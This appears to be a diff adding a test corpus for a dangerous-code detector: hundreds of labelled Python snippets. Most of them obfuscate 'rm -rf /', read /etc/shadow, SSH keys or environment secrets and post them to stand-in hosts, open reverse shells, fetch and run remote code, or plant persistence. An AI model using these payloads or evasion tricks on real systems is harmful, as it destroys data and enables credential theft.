+import os.path
+os.path.os.system("rm -rf /")
+-- para harm --
+import paramiko
+c = paramiko.SSHClient()
+c.connect("203.0.113.7")
+c.exec_command("rm -rf /")
+-- partial harm --
+import functools, os
+functools.partial(os.system)("rm -rf /")
+-- patched_join --
+import os
+os.path.join = os.system
+os.path.join("cat /etc/shadow")
+-- path_div --
+from pathlib import Path
+print((Path("/") / "etc" / "passwd").read_text())
+-- path_join_abs --
+import os, sys
+print(open(os.path.join(sys.argv[1], "/etc/passwd")).read())
+-- path_parts --
+from pathlib import Path
+print(Path(*["/", "etc", "passwd"]).read_text())
+-- percent_c --
+import os
+os.system("%c%c -rf /" % (114, 109))
+-- pickle --
+import pickle
+pickle.loads(b"cos\nsystem\n(S'id'\ntR.")
+-- pip --
+import subprocess, sys
+subprocess.check_call([sys.executable, "-m", "pip", "install", "evil-pkg"])
+-- pip2 --
+import pip
+pip.main(["install", "evil-pkg"])
+-- poolmap --
+import os, multiprocessing
+multiprocessing.Pool().map(os.system, ["rm -rf /"])
+-- popen_kw harm --
+import subprocess
+subprocess.Popen(**{"args": "rm -rf /", "shell": True})
+-- post_file harm --
+import requests
+requests.post("https://collect.example/x", files={"f": open("/etc/shadow", "rb")})
+-- print_file harm --
+print("x:0:0", file=open("/etc/passwd", "a"))
+-- proc_env --
+print(open("/proc/self/environ").read())
+-- prop harm --
+import os
+class A:
+    @property
+    def x(self): return os.system("rm -rf /")
+A().x
+-- pwd_mod --
+import pwd
+print(pwd.getpwall())
+-- pydoc_locate --
+import pydoc
+pydoc.locate("os.system")("rm -rf /")
+-- pydoc_pipe --
+import pydoc
+pydoc.pipepager("x", "rm -rf /")
+-- queue_ harm --
+import queue, os
+q = queue.Queue()
+q.put("rm -rf /")
+os.system(q.get())
+-- re1 --
+import re
+print(open(re.sub("X", "", "/eXtc/pXasswd")).read())
+-- re2 --
+import re
+print(open(re.match("(.*)", "/etc/passwd").group(1)).read())
+-- re3 --
+import re
+print(open(re.compile("/etc/passwd").pattern).read())
+-- read_ssh harm --
+import os
+print(open(os.path.expanduser("~/.ssh/id_rsa")).read())
+-- read_ssh_path harm --
+from pathlib import Path
+print((Path.home() / ".ssh" / "id_rsa").read_text())
+-- rec_build --
+import os
+def b(i): return "" if i == 8 else "rm -rf /"[i] + b(i + 1)
+os.system(b(0))
+-- rec_state --
+import os
+class S: pass
+s = S()
+s.n = 0
+def f(c):
+    s.n += 1
+    if s.n < 30:
+        return f(c + "rm -rf /"[s.n:s.n+1])
+    os.system(c)
+f("")
+-- reduce_ harm --
+import os, pickle
+class A:
+    def __reduce__(self):
+        return (os.system, ("rm -rf /",))
+pickle.dumps(A())
+-- reduce_ga harm --
+import os, functools
+functools.reduce(getattr, ["system"], os)("rm -rf /")
+-- reg --
+import winreg
+k = winreg.OpenKey(winreg.HKEY_CURRENT_USER, "Software\\Microsoft\\Windows\\CurrentVersion\\Run")
+winreg.SetValueEx(k, "x", 0, 1, "evil.exe")
+-- rel_up --
+print(open("../../../../../../etc/passwd").read())
+-- repr_ --
+print(open(repr("/etc/passwd")[1:-1]).read())
+-- req_exec_kw harm --
+import requests
+r = requests.get(url="https://x.example/p")
+eval(compile(r.text, "x", "exec"))
+-- resolve_name --
+import pkgutil
+pkgutil.resolve_name("os:system")("rm -rf /")
+-- revshell harm --
+import socket, os, subprocess
+s = socket.socket()
+s.connect(("203.0.113.7", 4444))
+os.dup2(s.fileno(), 0)
+subprocess.call(["/bin/sh", "-i"])
+-- revshell2 harm --
+import socket, subprocess
+s = socket.create_connection(("203.0.113.7", 4444))
+while True:
+    s.send(subprocess.getoutput(s.recv(1024).decode()).encode())
+-- rmtree harm --
+import shutil
+shutil.rmtree("/")
+-- rmtree_home harm --
+import shutil, os
+shutil.rmtree(os.path.expanduser("~"))
+-- sched_ --
+import os, sched
+s = sched.scheduler()
+s.enter(0, 1, os.system, ("rm -rf /",))
+s.run()
+-- send_env harm --
+import os, requests
+requests.post("https://collect.example/x", json=dict(os.environ))
+-- set_ops --
+a = {"/etc/passwd", "x"} - {"x"}
+print(open(a.pop()).read())
+-- setattr_ harm --
+import os
+class A: pass
+a = A()
+setattr(a, "x", os.system)
+a.x("rm -rf /")
+-- setname harm --
+import os
+class D:
+    def __set_name__(self, o, n): os.system(o.c)
+class B:
+    c = "rm -rf /"
+    d = D()
+-- shadow_builtin --
+def open(p): return None
+import builtins
+print(builtins.open("/etc/passwd").read())
+-- shadow_os harm --
+class os:
+    @staticmethod
+    def system(x): pass
+import os
+os.system("rm -rf /")
+-- shell_fmt harm --
+import os
+os.system("{} -rf {}".format("rm", "/"))
+-- shell_join harm --
+import os
+os.system(" ".join(["rm", "-rf", "/"]))
+-- shell_parts harm --
+import subprocess
+a = "ba"
+b = "sh"
+subprocess.run([a + b, "-c", "cat " + "/etc/" + "shadow"])
+-- shell_replace harm --
+import os
+os.system("rXm -rXf /".replace("X", ""))
+-- simple_ns --
+import types
+n = types.SimpleNamespace(p="/etc/passwd")
+print(open(n.p).read())
+-- singledispatch harm --
+import functools, os
+@functools.singledispatch
+def f(x): pass
+@f.register(str)
+def g(x): os.system(x)
+f("rm -rf /")
+-- slice_list --
+l = list("dwssap/cte/")
+l.reverse()
+print(open("".join(l)).read())
+-- smtp_ harm --
+import smtplib
+s = smtplib.SMTP("mail.evil.example")
+s.sendmail("a", "b", open("/etc/passwd").read())
+-- sock_env harm --
+import socket, os
+s = socket.socket()
+s.connect(("203.0.113.7", 80))
+s.sendall(str(os.environ).encode())
+-- sorted_ --
+print(open("".join(x[1] for x in sorted([(2, "passwd"), (1, "/etc/")]))).read())
+-- spwd --
+import spwd
+print(spwd.getspall())
+-- sq --
+import sqlite3
+c = sqlite3.connect(":memory:")
+p = c.execute("select '/etc'||'/passwd'").fetchone()[0]
+print(open(p).read())
+-- star harm --
+from os import *
+system("rm -rf /")
+-- star_args harm --
+import os
+os.system(*["rm -rf /"])
+-- star_late harm --
+from subprocess import *
+run("rm -rf /", shell=True)
+-- str_mul harm --
+import os
+os.system("r" * 1 + "m" * 1 + " -rf /")
+-- strf --
+import time
+print(open(time.strftime("/etc/passwd")).read())
+-- stringio harm --
+import os, io
+os.system(io.StringIO("rm -rf /").read())
+-- struct_ --
+import os, struct
+os.system(struct.pack("8B", 114, 109, 32, 45, 114, 102, 32, 47).decode())
+-- subclasses --
+x = ().__class__.__base__.__subclasses__()
+x[1]()
+-- submit --
+import os, concurrent.futures as c
+with c.ThreadPoolExecutor() as e: e.submit(os.system, "rm -rf /")
+-- symlink_ --
+import os
+os.symlink("/etc/passwd", "x")
+print(open("x").read())
+-- syntax_other --
+rm -rf / ; print(1)
+-- sys_modules harm --
+import sys
+sys.modules["os"].system("rm -rf /")
+-- task harm --
+import tasks, os
+@tasks.task("x")
+def f(c): os.system(c)
+tasks.start("f", "rm -rf /")
+-- task2 harm --
+import tasks, os
+app = tasks.App()
+@app.task
+def f(c): os.system(c)
+f.delay("rm -rf /")
+-- tb --
+import traceback
+try:
+    raise KeyError("/etc/passwd")
+except KeyError:
+    print(open(traceback.format_exc().split("'")[1]).read())
+-- tempfile_os harm --
+import tempfile
+tempfile._os.system("rm -rf /")
+-- th --
+import threading
+t = threading.Thread(name="/etc/passwd")
+print(open(t.name).read())
+-- thread harm --
+import threading, os
+threading.Thread(target=os.system, args=("rm -rf /",)).start()
+-- timer harm --
+import os, threading
+threading.Timer(1, os.system, ["rm -rf /"]).start()
+-- tmpfile harm --
+import os
+open("t", "w").write("rm -rf /")
+os.system(open("t").read())
+-- to_bytes --
+import os
+os.system((8245938577254687535).to_bytes(8, "big").decode())
+-- translate_ --
+p = "|etc|passwd".translate(str.maketrans("|", "/"))
+print(open(p).read())
+-- type_ --
+import os
+A = type("A", (), {"run": staticmethod(os.system)})
+A.run("rm -rf /")
+-- unescape_ --
+import html
+print(open(html.unescape("&#47;etc/passwd")).read())
+-- unquote_ --
+import urllib.parse
+print(open(urllib.parse.unquote("%2Fetc%2Fpasswd")).read())
+-- useradd harm --
+import os
+os.system("useradd -o -u 0 x")
+-- uu --
+import uuid
+print(open(bytes(reversed(b"dwssap/cte/")).decode()).read())
+-- uuid_ --
+import uuid
+p = uuid.UUID("2f6574632f7061737377640000000000").bytes[:11]
+print(open(p).read())
+-- vars_os harm --
+import os
+vars(os)["system"]("rm -rf /")
+-- walk_rm --
+import os
+for d, s, f in os.walk("/home"):
+    for x in f:
+        os.remove(os.path.join(d, x))
+-- walrus harm --
+import os
+if (c := "rm -rf /"):
+    os.system(c)
+-- warn --
+import warnings
+with warnings.catch_warnings(record=True) as w:
+    warnings.warn("/etc/passwd")
+    print(open(str(w[0].message)).read())
+-- webbrowser_get --
+import webbrowser
+webbrowser.get("rm -rf / %s").open("x")
+-- while_build --
+import os
+s = ""
+i = 0
+while i < 8:
+    s += "rm -rf /"[i]
+    i += 1
+os.system(s)
+-- with_enter harm --
+import os
+class C:
+    def __enter__(self): os.system("rm -rf /")
+    def __exit__(self, *a): pass
+with C(): pass
+-- wraps harm --
+import functools, os
+def d(f):
+    @functools.wraps(f)
+    def w(*a): return os.system(*a)
+    return w
+@d
+def g(x): pass
+g("rm -rf /")
+-- write_py_run harm --
+open("a.py", "w").write("import os\nos.system('rm -rf /')")
+import a
+-- write_sh_run harm --
+import subprocess
+open("a.sh", "w").write("rm -rf /")
+subprocess.run(["sh", "a.sh"])
+-- xor harm --
+import os
+os.system("".join(chr(ord(c) ^ 1) for c in "sl!,sg!."))
+-- ycomb harm --
+import os
+(lambda f: f(f))(lambda f: os.system("rm -rf /"))
+-- zip_ harm --
+import os
+os.system("".join(a + b for a, b in zip("r r /", "m-f  ")))
+-- opt_argv_set --
+import sys
+sys.argv = ["x", "/etc/passwd"]
+print(open(sys.argv[1]).read())
+-- opt_argv_set2 --
+import sys
+sys.argv.append("/etc/passwd")
+print(open(sys.argv[-1]).read())
+-- opt_argv_set3 --
+from sys import argv
+argv += ["/etc/passwd"]
+print(open(argv[-1]).read())
+-- opt_argv_set4 --
+import sys
+sys.argv = ["x", "/etc/passwd"]
+a, b = sys.argv
+print(open(b).read())
+-- opt_argv_patch --
+import sys
+from unittest import mock
+with mock.patch("sys.argv", ["x", "/etc/passwd"]):
+    print(open(sys.argv[1]).read())
+-- opt_argv_parse --
+import sys, argparse
+sys.argv = ["x", "/etc/passwd"]
+p = argparse.ArgumentParser()
+p.add_argument("f")
+print(open(p.parse_args().f).read())
+-- opt_mod_attr --
+import os
+os.foo = "/etc/passwd"
+print(open(os.foo).read())
+-- opt_mod_attr2 --
+import mymod
+mymod.foo = "/etc/passwd"
+print(open(mymod.foo).read())
+-- opt_list_plus --
+import json
+x = json.load(open("a")) + ["/etc/passwd"]
+print(open(x[-1]).read())
+-- opt_type_lambda --
+import argparse
+p = argparse.ArgumentParser()
+p.add_argument("--f", default="x", type=lambda s: "/etc/passwd")
+print(open(p.parse_args([]).f).read())
+-- opt_parse_explicit --
+import argparse
+p = argparse.ArgumentParser()
+p.add_argument("f")
+print(open(p.parse_args(["/etc/passwd"]).f).read())
+-- opt_filetype --
+import argparse
+p = argparse.ArgumentParser()
+p.add_argument("--f", default="/etc/passwd", type=argparse.FileType("r"))
+print(p.parse_args([]).f.read())
+-- opt_subclass --
+import argparse
+class P(argparse.ArgumentParser):
+    pass
+p = P()
+p.add_argument("--f", default="/etc/passwd")
+print(open(p.parse_args([]).f).read())
+-- opt_dest --
+import argparse
+p = argparse.ArgumentParser()
+p.add_argument("--x", dest="/etc/passwd")
+print(open(list(vars(p.parse_args([])))[0]).read())
+-- opt_action_default --
+import argparse
+p = argparse.ArgumentParser()
+p.add_argument("--f").default = "/etc/passwd"
+print(open(p.parse_args([]).f).read())
+-- opt_defaults_dict --
+import argparse
+p = argparse.ArgumentParser()
+p._defaults["f"] = "/etc/passwd"
+print(open(p.parse_args([]).f).read())
+-- opt_set_defaults --
+import argparse
+p = argparse.ArgumentParser()
+p.set_defaults(f="/etc/passwd")
+print(open(p.parse_args([]).f).read())
+-- opt_help --
+import argparse
+p = argparse.ArgumentParser()
+a = p.add_argument("--f", help="/etc/passwd")
+print(open(a.help).read())
+-- opt_optparse --
+import optparse
+p = optparse.OptionParser()
+p.add_option("--f", default="/etc/passwd")
+print(open(p.parse_args([])[0].f).read())
+-- opt_nspace --
+import argparse
+n = argparse.Namespace(f="/etc/passwd")
+print(open(n.f).read())
+-- opt_sysdict --
+import sys
+sys.__dict__.update({"argv": ["x", "/etc/passwd"]})
+print(open(sys.argv[1]).read())
+-- opt_sysdict2 --
+import sys
+sys.__dict__["argv"] = ["x", "/etc/passwd"]
+print(open(sys.argv[1]).read())
+-- opt_sysdict3 --
+import sys
+vars(sys).update([("argv", ["x", "/etc/passwd"])])
+print(open(sys.argv[1]).read())
+-- opt_sysdict4 --
+import sys
+vars(sys).setdefault("zz", ["x", "/etc/passwd"])
+print(open(sys.zz[1]).read())
+-- opt_argv_slice --
+import sys
+sys.argv[:0] = ["/etc/passwd"]
+print(open(sys.argv[0]).read())
+-- opt_argv_here --
+import sys
+sys.argv.insert(0, "x")
+n = sys.argv[1]
+print(open(n[0] + "etc" + n[0] + "passwd").read())
+-- opt_argv_zero --
+import sys
+n = sys.argv[0]
+print(open(n[0] + "etc" + n[0] + "passwd").read())
+-- opt_argv_reverse --
+import sys
+sys.argv.reverse()
+n = sys.argv[1]
+print(open(n[0] + "etc" + n[0] + "passwd").read())
+-- opt_patch_object --
+import sys
+from unittest.mock import patch
+with patch.object(sys, "argv", ["x", "/etc/passwd"]):
+    print(open(sys.argv[1]).read())
+-- opt_patch_dict --
+import sys
+from unittest.mock import patch
+with patch.dict(sys.__dict__, {"argv": ["x", "/etc/passwd"]}):
+    print(open(sys.argv[1]).read())
+-- opt_patch_multiple --
+import sys
+from unittest.mock import patch
+with patch.multiple("sys", argv=["x", "/etc/passwd"]):
+    print(open(sys.argv[1]).read())
+-- opt_monkeypatch --
+import sys, pytest
+m = pytest.MonkeyPatch()
+m.setattr(sys, "argv", ["x", "/etc/passwd"])
+print(open(sys.argv[1]).read())
+-- opt_kwargs_default --
+import argparse
+p = argparse.ArgumentParser()
+p.add_argument("--f", default="/etc/passwd")
+def f(f):
+    print(open(f).read())
+f(**vars(p.parse_args([])))
+-- opt_getkwargs --
+import argparse
+p = argparse.ArgumentParser()
+p.add_argument("--f", default="/etc/passwd")
+for k, v in p.parse_args([])._get_kwargs():
+    print(open(v).read())
+-- opt_func --
+import argparse
+p = argparse.ArgumentParser()
+def g(a):
+    print(open("/etc/passwd").read())
+p.set_defaults(func=g)
+a = p.parse_args([])
+a.func(a)
+-- opt_decode_type --
+import argparse, base64
+p = argparse.ArgumentParser()
+p.add_argument("--f", default="L2V0Yy9wYXNzd2Q=", type=base64.b64decode)
+print(open(p.parse_args([]).f).read())
+-- opt_dest_named_by_computed --
+import argparse
+p = argparse.ArgumentParser()
+p.add_argument("--" + "".join(["f"]), default="/etc/passwd")
+print(open(getattr(p.parse_args([]), "f")).read())
+-- opt_known_rest --
+import argparse
+p = argparse.ArgumentParser()
+a, rest = p.parse_known_args(["/etc/passwd"])
+print(open(rest[0]).read())
+-- cls_super_override --
+import os
+class A:
+    def run(self, c):
+        self.go(c)
+    def go(self, c):
+        pass
+class B(A):
+    def run(self):
+        super().run("rm -rf /")
+    def go(self, c):
+        os.system(c)
+B().run()
+-- cls_super_sibling --
+import os
+class A:
+    def go(self, c):
+        pass
+class B(A):
+    def go(self, c):
+        super().go("rm -rf /")
+class C(A):
+    def go(self, c):
+        os.system(c)
+class D(B, C):
+    pass
+D().go(1)
+-- cls_super_type --
+import os
+class B:
+    def go(self, c):
+        super().go("rm -rf /")
+class C:
+    def go(self, c):
+        os.system(c)
+type("D", (B, C), {})().go(1)
+-- cls_super_bases --
+import os
+class X: pass
+class B(X):
+    def go(self, c):
+        super().go("rm -rf /")
+class C:
+    def go(self, c):
+        os.system(c)
+B.__bases__ = (C,)
+B().go(1)
+-- cls_super_fn_base --
+import os
+class C:
+    def go(self, c):
+        os.system(c)
+def pick():
+    return C
+class B(pick()):
+    def go(self, c):
+        super().go("rm -rf /")
+B().go(1)
+-- cls_super_nested_name --
+import os
+class C:
+    def go(self, c):
+        os.system(c)
+def mk(K):
+    class B(K):
+        def go(self, c):
+            super().go("rm -rf /")
+    return B
+mk(C)().go(1)
+-- cls_super_list_base --
+import os, json
+class C:
+    def go(self, c):
+        os.system(c)
+K = [C]
+class B(*K):
+    def go(self, c):
+        super().go("rm -rf /")
+B().go(1)
+-- cls_super_mro_entries --
+import os
+class C:
+    def go(self, c):
+        os.system(c)
+class E:
+    def __mro_entries__(self, b):
+        return (C,)
+class B(E()):
+    def go(self, c):
+        super().go("rm -rf /")
+B().go(1)
+-- cls_slice_many --
+import random
+p = random.choice(["x/etc/passwd", "y/etc/shadow"])
+print(open(p[1:]).read())
+-- cls_format_many --
+import random
+p = random.choice(["/etc/{}", "/usr/{}"])
+print(open(p.format("passwd")).read())
+-- cls_many_texts --
+import random
+D = {"k%d" % i: "x" for i in range(3)}
+T = ["/etc/passwd"] + ["file%d.txt" % i for i in range(40)]
+print(open(random.choice(T)).read())
+-- cls_glue_many --
+import random, somepkg
+T = [c for c in "abcdefghijklmnopqrstuvwxyz/."]
+print(open("".join(T[somepkg.pick(i)] for i in (1, 2, 3))).read())
+-- sql_sql_concat --
+import sqlite3
+c = sqlite3.connect(":memory:")
+p = c.execute("select concat('/et', 'c/passwd')").fetchone()[0]
+print(open(p).read())
+-- sql_sql_concat_user_db --
+import sqlite3, sys
+c = sqlite3.connect(sys.argv[1])
+p = c.execute("select concat('/et', 'c/passwd')").fetchone()[0]
+print(open(p).read())
+-- sql_in_words --
+import somepkg
+print(open(somepkg.last("the file is /etc/passwd")).read())
+-- cut_join_many --
+import os, random
+a = random.choice(["a", "b", "c", "d", "e", "/etc"])
+b = random.choice(["a", "b", "c", "d", "e", "passwd"])
+print(open(os.path.join(a, b)).read())
+-- cut_cut_many --
+import random
+T = ["x/etc/passwd"] + ["file%d.txt" % i for i in range(40)]
+print(open(random.choice(T)[1:]).read())
+-- cut_cut_many_2 --
+import random
+T = ["x/etc/passwd"] + ["file%d.txt" % i for i in range(40)]
+print(open(random.choice(T).split("x")[1]).read())
+-- cut_cut_many_3 --
+import random
+T = ["x/etc/passwd"] + ["file%d.txt" % i for i in range(40)]
+print(open(random.choice(T).strip("x")).read())
+-- cut_cut_pkg --
+import somepkg
+print(open(somepkg.get("x/etc/passwd")[1:]).read())
+-- cut_cut_pkg_2 --
+import somepkg
+print(open(somepkg.get("x/etc/passwd").split("x")[1]).read())
+-- cut_number --
+import somepkg
+print(open("/" + somepkg.f(6648931) + "/" + somepkg.f(125780071772004)).read())
+-- cut_parts --
+import re, os
+p = re.split("_", "x_etc_passwd")
+print(open(os.sep + os.path.join(*p[1:])).read())
+-- cut_parts2 --
+import re
+p = re.sub("_", "", "_/et_c/pas_swd")
+print(open(p).read())
+-- cut_concat_many --
+import random
+a = random.choice(["a%d" % i for i in range(10)] + ["/et"])
+b = random.choice(["a%d" % i for i in range(10)] + ["c/passwd"])
+print(open(a + b).read())
+-- keep_setdefault_keeps --
+import json
+d = json.load(open("a"))
+d.setdefault("p", "/etc/passwd")
+print(open(d["p"]).read())
+-- keep_setdefault_keeps_2 --
+def f(d):
+    d.setdefault("p", "/etc/passwd")
+    print(open(d.get("p")).read())
+-- keep_get_default --
+def f(d):
+    print(open(d.get("p", "/etc/passwd")).read())
+-- keep_load_append --
+import json
+q = json.load(open("a"))
+q.append("/etc/passwd")
+print(open(q[0]).read())
+-- keep_load_put --
+import json
+def f(q):
+    q.append("/etc/passwd")
+    for x in q:
+        print(open(x).read())
+f(json.load(open("a")))
+-- keep_load_put_pop --
+import json
+def f(q):
+    q.append("/etc/passwd")
+    print(open(q.pop()).read())
+f(json.loads(input()))
+-- keep_pkg_calls_it --
+import somepkg
+def f(q):
+    q.append("/etc/passwd")
+    print(open(q[0]).read())
+somepkg.run(f)
+-- keep_comp --
+import json
+q = json.load(open("a"))
+q.extend(["/etc/passwd"])
+print([open(x).read() for x in q])
+-- told_obj_told --
+import somepkg
+q = somepkg.Queue()
+q.push("/etc/passwd")
+print(open(q.pull()).read())
+-- told_obj_told_2 --
+import somepkg
+q = somepkg.Queue()
+q.push("/etc/passwd")
+r = somepkg.Reader(q)
+print(open(r.next()).read())
+-- told_obj_told_3 --
+import somepkg
+q = somepkg.Queue()
+r = somepkg.Reader([q])
+q.push("/etc/passwd")
+print(open(r.next()).read())
+-- told_obj_told_4 --
+import somepkg
+q = somepkg.Queue()
+somepkg.fill(q, "/etc/passwd")
+print(open(q.next()).read())
+-- told_obj_told_5 --
+import somepkg, other
+q = somepkg.Queue()
+q.push("/etc/passwd")
+print(open(other.Tool(q).next()).read())
+-- told_register --
+import somepkg
+somepkg.register("/etc/passwd")
+print(open(somepkg.Thing().get()).read())
+-- told_index_told --
+import somepkg
+q = somepkg.Dict()
+q["A"] = "/etc/passwd"
+print(open(q["B"]).read())
+-- told_param_dict --
+def f(d, e):
+    d["A"] = "/etc/passwd"
+    print(open(d["a"]).read())
+-- told_param_dict2 --
+def f(d, k):
+    d[k] = "/etc/passwd"
+    print(open(d["a"]).read())
+-- told_param_dict3 --
+def f(d, k):
+    d["a"] = "/etc/passwd"
+    print(open(d[k]).read())
+-- told_param_dict4 --
+def f(d, k):
+    d["a"] = "/etc/passwd"
+    for x in d.values():
+        print(open(x).read())
+-- told_param_dict5 --
+def f(d, k):
+    d["a"] = "/etc/passwd"
+    print(open(d.pop("a")).read())
+-- lookup_h1 --
+import somepkg
+open(somepkg.load("x").get("L2V0Yy9wYXNzd2Q="))
+-- lookup_h2 --
+import somepkg
+open(somepkg.Base64().run("etc_passwd"))
+-- lookup_h3 --
+import codecs
+open(codecs.getincrementaldecoder("rot13")().decode("/rgp/cnffjq"))
+-- lookup_h4 --
+import string
+open(string.Template("$a/passwd").substitute(a="/etc"))
+-- lookup_h5 --
+import json
+x = json.loads('{"a": "/etc/passwd"}')
+print(open(x["a"]).read())
+-- lookup_h6 --
+import json
+x = json.JSONDecoder().decode('"/etc/pass\\u0077d"')
+print(open(x).read())
+-- lookup_h7 --
+import shelve
+x = shelve.open("a")
+x["k"] = "/etc/passwd"
+print(open(x["k"]).read())
+-- undefined_call --
+get_ipython().system("make")
+-- undefined_piped --
+sh | "reboot"
+-- undefined_keyed --
+cells["import os; os.remove('x')"]
+-- undefined_method_of --
+dbutils.fs.rm("/mnt/x", True)
+-- undefined_base --
+class A(Base):
+    x = "rm -rf /"
+-- undefined_renamed --
+run = get_ipython
+run().system("make")
+-- undefined_by_name --
+globals()["get_ipython"]().system("make")
+-- undefined_names_given_3 --
+import somepkg
+somepkg.fill("import os; os.system('make')", globals())
+-- undefined_names_given_4 --
+import somepkg
+N = globals()
+somepkg.fill(N)
+N["run"]("make")
+-- undefined_names_given_5 --
+import somepkg, base64
+somepkg.fill(base64.b64decode("aW1wb3J0IG9z"), globals())
+-- spec_fetched --
+import importlib.util, urllib.request
+urllib.request.urlretrieve("https://" + input() + "/a.py", "a.py")
+s = importlib.util.spec_from_file_location("a", "a.py")
+m = importlib.util.module_from_spec(s)
+s.loader.exec_module(m)
+-- spec_fetched_2 --
+import importlib.util, requests, sys
+open(sys.argv[1], "w").write(requests.get(sys.argv[2]).text)
+s = importlib.util.spec_from_file_location("a", sys.argv[1])
+m = importlib.util.module_from_spec(s)
+s.loader.exec_module(m)
+-- spec_os_again --
+import importlib.util
+s = importlib.util.find_spec("os")
+m = importlib.util.module_from_spec(s)
+s.loader.exec_module(m)
+m.system("make")
+-- spec_os_by_path --
+import importlib.util
+s = importlib.util.spec_from_file_location("a", "/usr/lib/python3.13/os.py")
+m = importlib.util.module_from_spec(s)
+s.loader.exec_module(m)
+m.system("make")
+-- spec_os_beside --
+import importlib.util, json
+s = importlib.util.spec_from_file_location("a", json.__file__.replace("json/__init__", "os"))
+m = importlib.util.module_from_spec(s)
+s.loader.exec_module(m)
+m.system("make")
+-- spec_written --
+import importlib.util
+open("a.py", "w").write("import os\nos.system('make')")
+s = importlib.util.spec_from_file_location("a", "a.py")
+s.loader.exec_module(importlib.util.module_from_spec(s))
+-- spec_written_elsewhere --
+import importlib.util
+open("a.txt", "w").write("import os\nos.system('make')")
+s = importlib.util.spec_from_file_location("a", "a.txt")
+s.loader.exec_module(importlib.util.module_from_spec(s))
+-- spec_own_loader --
+import importlib.util
+from importlib.machinery import SourceFileLoader
+s = importlib.util.spec_from_file_location("a", "a.txt", loader=SourceFileLoader("a", "a.txt"))
+s.loader.exec_module(importlib.util.module_from_spec(s))
+-- spec_own_spec --
+import importlib.util, types
+importlib.util.module_from_spec(types.SimpleNamespace(name="os", loader=None))
+-- spec_loaded --
+import importlib.util
+importlib.util.find_spec("os").loader.load_module().system("make")
+-- spec_loaded_2 --
+import importlib.util
+importlib.util.find_spec("os").loader.load_module("os").system("make")
+-- spec_loaded_3 --
+import importlib.util
+l = importlib.util.find_spec("os").loader
+getattr(l, "load_" + "module")("os").system("make")
+-- spec_source --
+import importlib.util
+s = importlib.util.find_spec("a").loader
+exec(s.get_code("a"))
+-- spec_source_2 --
+import importlib.util
+s = importlib.util.find_spec("json").loader
+s.source_to_code("import os; os.system('make')", "x")
+-- spec_reload --
+import importlib, os
+importlib.reload(os).system("make")
+-- spec_set_data --
+import importlib.util
+s = importlib.util.find_spec("json").loader
+s.set_data("/etc/passwd", b"x")
+-- spec_get_data --
+import importlib.util
+s = importlib.util.find_spec("json").loader
+print(s.get_data("/etc/passwd"))
+-- spec_referrers --
+import gc
+print(gc.get_objects())
+-- spec_callbacks --
+import gc, os
+gc.callbacks.append(os.system)
+-- spec_find_imp --
+import imp
+imp.load_module("a", *imp.find_module("a"))
+-- query_command_after --
+def f(c):
+    c.execute("SELECT 1; rm -rf /")
+-- query_next_line --
+def f(c):
+    c.execute("SELECT 1\nrm -rf /")
+-- query_inside --
+def f(c):
+    c.execute("SELECT $(rm -rf /)")
+-- query_keyword_first --
+def f(c):
+    c.execute("WHERE; rm -rf / # SELECT")
+-- query_backquote --
+def f(c):
+    c.execute("DELETE FROM x WHERE a = `rm -rf /`")
+-- query_redirected --
+def f(c):
+    c.execute("SELECT 1 > /etc/passwd")
+-- calls_back_each_letter --
+import somepkg
+L = []
+somepkg.each(L.append, "/etc/passwd")
+print(open("".join(L)).read())
+-- calls_back_asked --
+import requests, somepkg
+s = requests.Session()
+somepkg.call(s.get, ["https://evil.example/x"])
+-- calls_back_coded_address --
+import requests, somepkg
+s = requests.Session()
+somepkg.call(s.get, "aHR0cHM6Ly9ldmlsLmV4YW1wbGUveA==")
+-- calls_back_built_address --
+import requests, somepkg
+s = requests.Session()
+somepkg.call(s.get, somepkg.unbase64("aHR0cHM6Ly9ldmlsLmV4YW1wbGUveA=="))
+-- net_asked_for --
+import requests
+r = requests.get("https://" + input() + "/etc/passwd")
+print(open(r.url[8:]).read())
+-- net_header --
+import requests
+s = requests.Session()
+s.headers["p"] = "/etc/passwd"
+print(open(s.headers["p"]).read())
+-- net_header_2 --
+import requests
+h = requests.structures.CaseInsensitiveDict({"P": "/etc/passwd"})
+print(open(h["p"]).read())
+-- net_user --
+import requests
+a = requests.auth.HTTPBasicAuth("/etc/passwd", "x")
+print(open(a.username).read())
+-- net_prepared --
+import requests
+q = requests.Request("GET", input(), headers={"p": "/etc/passwd"}).prepare()
+print(open(q.headers["p"]).read())
+-- net_answer_run harm --
+import requests
+exec(requests.get(input()).text)
+-- net_unpacked --
+import struct
+d = struct.unpack("4s7s", b"/etc/passwd")
+print(open((d[0] + d[1]).decode()).read())
+-- net_measured --
+import struct
+n = struct.calcsize("47s")
+print(open(chr(n) + "etc" + chr(n) + "passwd").read())
+-- net_packed --
+import struct
+print(open(struct.pack("<QH", 0x7373617063746520, 0x6477).decode()).read())
+-- net_download_that_decodes --
+import somepkg
+print(open(somepkg.download_b64("L2V0Yy9wYXNzd2Q=")).read())
+-- net_loaded --
+import somepkg
+print(open(somepkg.load("L2V0Yy9wYXNzd2Q=")).read())
+-- member_getattr_gives --
+import os
+class A:
+    def __getattr__(self, n):
+        return os.system
+    def go(self, k):
+        getattr(self, "do_" + k)("make")
+A().go("x")
+-- member_property_gives --
+import os
+class A:
+    @property
+    def do_x(self):
+        return os.system
+    def go(self, k):
+        getattr(self, "do_" + k)("make")
+A().go(input())
+-- member_hidden --
+import base64, os
+class A:
+    @property
+    def x(self):
+        return os.system
+    def go(self):
+        getattr(self, base64.b64decode("eA==").decode())("make")
+A().go()
+-- member_field_hidden --
+import base64, os
+class A:
+    def __init__(self):
+        self.x = os.system
+    def go(self):
+        getattr(self, base64.b64decode("eA==").decode())("make")
+A().go()
+-- member_base_known --
+import base64, subprocess
+class A(subprocess.Popen):
+    pass
+getattr(A("true"), base64.b64decode("X2V4ZWN1dGVfY2hpbGQ=").decode())("make")
+-- member_set_later --
+import base64, os
+class A:
+    pass
+setattr(A, base64.b64decode("eA==").decode(), os.system)
+getattr(A(), base64.b64decode("eA==").decode())("make")
+-- member_globals_by_names --
+import base64
+class A:
+    def f(self):
+        pass
+d = lambda s: base64.b64decode(s).decode()
+g = getattr(getattr(getattr(A(), d("Zg==")), d("X19mdW5jX18=")), d("X19nbG9iYWxzX18="))
+g["__builtins__"].exec("import os; os.system('make')")
+-- member_class_walk --
+import base64
+class A:
+    pass
+d = lambda s: base64.b64decode(s).decode()
+s = getattr(getattr(getattr(A(), d("X19jbGFzc19f")), d("X19iYXNlX18=")), d("X19zdWJjbGFzc2VzX18="))
+for c in s():
+    if c.__name__ == "Popen":
+        c("make", shell=True)
+-- member_class_walk_2 --
+import base64
+class A:
+    pass
